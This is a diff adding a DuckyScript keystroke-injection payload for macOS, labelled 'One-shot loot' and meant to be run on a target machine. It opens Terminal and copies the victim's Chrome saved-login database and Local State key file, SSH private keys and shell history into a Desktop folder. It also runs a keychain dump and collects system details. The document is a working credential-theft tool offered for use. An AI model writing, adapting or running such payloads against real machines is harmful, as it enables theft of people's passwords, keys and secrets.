@@ -1,0 +1,19 @@
+REM TITLE: One-shot loot - browser data, keychain dump, SSH keys, shell history and system info into ~/Desktop/loki-loot
+REM OS: macOS
+REM RISK: medium - copies local data
+REM REQUIRES: macOS Terminal
+REM USAGE: arm + run on the target
+DELAY 600
+CMD SPACE
+DELAY 900
+STRING terminal
+ENTER
+DELAY 1600
+STRINGLN mkdir -p ~/Desktop/loki-loot
+STRINGLN cp "$HOME/Library/Application Support/Google/Chrome/Default/Login Data" ~/Desktop/loki-loot/chrome-logins.db 2>/dev/null
+STRINGLN cp "$HOME/Library/Application Support/Google/Chrome/Local State" ~/Desktop/loki-loot/chrome-local-state.json 2>/dev/null
+STRINGLN cp -R ~/.ssh ~/Desktop/loki-loot/ssh 2>/dev/null
+STRINGLN cat ~/.zsh_history ~/.bash_history > ~/Desktop/loki-loot/shell-history.txt 2>/dev/null
+STRINGLN security dump-keychain > ~/Desktop/loki-loot/keychain-dump.txt 2>/dev/null
+STRINGLN system_profiler SPHardwareDataType SPSoftwareDataType > ~/Desktop/loki-loot/system.txt
+STRINGLN open ~/Desktop/loki-loot
